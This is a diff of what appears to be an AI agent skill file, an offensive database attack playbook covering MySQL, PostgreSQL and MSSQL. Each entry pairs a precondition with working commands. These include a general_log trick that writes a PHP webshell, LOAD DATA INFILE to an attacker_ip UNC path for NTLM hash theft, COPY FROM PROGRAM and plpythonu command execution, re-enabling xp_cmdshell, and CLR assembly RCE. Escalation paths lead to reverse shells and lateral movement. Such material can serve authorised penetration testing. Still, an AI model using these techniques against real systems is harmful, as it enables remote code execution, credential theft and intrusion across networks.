@@ -28,6 +28,8 @@ allowed-tools: Read,Grep,Glob,Bash
 ## MySQL
 
 ### Rogue MySQL Server Client Attack
+
+
 - **Signal**: Target application connects externally as a MySQL client (or the connection string is controllable)
 - **Hypothesis**: The MySQL client protocol's LOCAL DATA INFILE can be passively exploited by the server to steal client files
 - **Verify**: Start a malicious MySQL server → when the client connects, reply with xFB + target file path → the client automatically sends the file content via LOCAL INFILE → no client-side action needed
@@ -35,6 +37,8 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Sensitive file theft → credential discovery → lateral movement
 
 ### FEDERATED Engine Chained Lateral Movement (A→B→C)
+
+
 - **Signal**: MySQL has the FEDERATED engine and it is accessible
 - **Hypothesis**: The FEDERATED engine can cascade multi-level lateral tables, turning MySQL into an internal network proxy
 - **Verify**: CREATE SERVER defines the remote MySQL → CREATE TABLE ENGINE=FEDERATED CONNECTION points to the remote → query remote data like a local table → cascade A→B→C multi-level → use response time differences to determine whether internal network ports are open
@@ -42,6 +46,8 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Multi-hop lateral movement → pivot from the database to the application server
 
 ### general_log Writing Webshell (Non-traditional Path)
+
+
 - **Signal**: MySQL has the FILE privilege but secure_file_priv is empty (INTO OUTFILE is disabled)
 - **Hypothesis**: general_log can write SQL statements into any file, stealthier than INTO OUTFILE
 - **Verify**: `SET global general_log_file='/var/www/html/shell.php'` → `SET global general_log=ON` → `SELECT '<?php system($_GET["c"]);?>'` → general_log writes the SQL statement into the log file → the log file is the Webshell
@@ -49,6 +55,8 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Webshell → server control → internal network lateral movement
 
 ### MySQL UNC Path NTLM Theft
+
+
 - **Signal**: Target MySQL runs on Windows
 - **Hypothesis**: LOAD DATA INFILE/LOAD_FILE triggers UNC path resolution → SMB authentication → NTLMv2 hash leak
 - **Verify**: `LOAD DATA INFILE '\\\\attacker_ip\\share\\file'` → triggers UNC path resolution → SMB authentication → Responder captures the NTLMv2 hash → in a domain environment the machine account can be used for RBCD attack
@@ -60,6 +68,8 @@ allowed-tools: Read,Grep,Glob,Bash
 ## PostgreSQL
 
 ### COPY PROGRAM RCE
+
+
 - **Signal**: PostgreSQL 9.3+ superuser
 - **Hypothesis**: COPY FROM PROGRAM can directly execute OS commands and capture the output
 - **Verify**: `CREATE TABLE cmd(cmd_output text); COPY cmd FROM PROGRAM 'id'; SELECT * FROM cmd;` → shell command output written directly into the table
@@ -67,6 +77,8 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: OS command execution → reverse shell → server control
 
 ### PL/PythonU RCE + Large Object UDF
+
+
 - **Signal**: PostgreSQL superuser and the plpythonu extension is available
 - **Hypothesis**: Stored procedure languages can directly execute OS commands. If the extension is unavailable, Large Object + libc UDF is an option
 - **Verify**: `CREATE EXTENSION plpythonu; CREATE FUNCTION exec(cmd text) RETURNS text AS $$ import subprocess; return subprocess.check_output(cmd, shell=True) $$ LANGUAGE plpythonu;` → fallback: Large Object export + compile UDF using the libc system library (no external files introduced)
@@ -78,6 +90,8 @@ allowed-tools: Read,Grep,Glob,Bash
 ## MSSQL
 
 ### xp_cmdshell Enable + OLE Automation Alternative
+
+
 - **Signal**: MSSQL has sysadmin or CONTROL SERVER
 - **Hypothesis**: xp_cmdshell is disabled but can be re-enabled, or OLE Automation as an alternative
 - **Verify**: `EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';` → alternative: `sp_OACreate 'WScript.Shell'` OLE Automation → sp_OAMethod executes commands
@@ -85,6 +99,8 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: OS control → internal network lateral movement
 
 ### Linked Server Multi-level Chained Lateral Movement
+
+
 - **Signal**: MSSQL has a Linked Server configuration
 - **Hypothesis**: Linked Servers can cascade into an A→B→C→Z chain, executing commands hop by hop
 - **Verify**: `SELECT * FROM sys.servers` discovers Linked Servers → OPENQUERY / EXECUTE AT executes on the remote → enable xp_cmdshell at each hop → multi-level chain A→B→C→Z → cross-forest trust exploitation
@@ -92,6 +108,8 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Hop-by-hop penetration → cross-domain/cross-forest access
 
 ### MSSQL Credential Extraction + CLR Assembly RCE
+
+
 - **Signal**: MSSQL dbo privilege or CREATE ASSEMBLY permission
 - **Hypothesis**: CLR assemblies can load .NET code for RCE. Database credentials can be extracted for lateral movement
 - **Verify**: Extract database link passwords → create a CLR assembly `CREATE ASSEMBLY [Shell] FROM <hex_assembly>` → create a stored procedure calling the CLR → EXEC executes commands
